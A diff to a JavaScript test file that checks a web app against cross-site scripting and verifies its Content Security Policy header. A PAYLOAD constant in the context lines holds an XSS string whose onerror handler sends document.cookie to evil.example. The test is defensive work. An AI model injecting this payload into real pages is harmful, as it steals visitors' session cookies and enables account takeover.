@@ -12,7 +12,7 @@
  */
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { convexApi, firstProductId, http, httpSkip, newBackend, readRepoFile, rejects, signIn, walkRepo } from "./lib.mjs";
+import { bothTest, convexApi, firstProductId, http, newBackend, readRepoFile, rejects, signIn, walkRepo } from "./lib.mjs";
 
 const PAYLOAD = `<img src=x onerror="fetch('https://evil.example/?c='+document.cookie)"><script>alert(1)</script>`;
 
@@ -50,10 +50,8 @@ test("review text is rendered as a React text node, never as HTML", () => {
   }
 });
 
-test("pages ship a CSP that blocks plugins, base hijack and framing", async (ctx) => {
-  const skip = await httpSkip();
-  if (skip) return ctx.skip(skip);
-  const res = await http("/products");
+bothTest("pages ship a CSP that blocks plugins, base hijack and framing", async () => {
+  const res = await http("/");
   const csp = res.headers.get("content-security-policy") ?? "";
   assert.match(csp, /object-src 'none'/);
   assert.match(csp, /base-uri 'self'/);
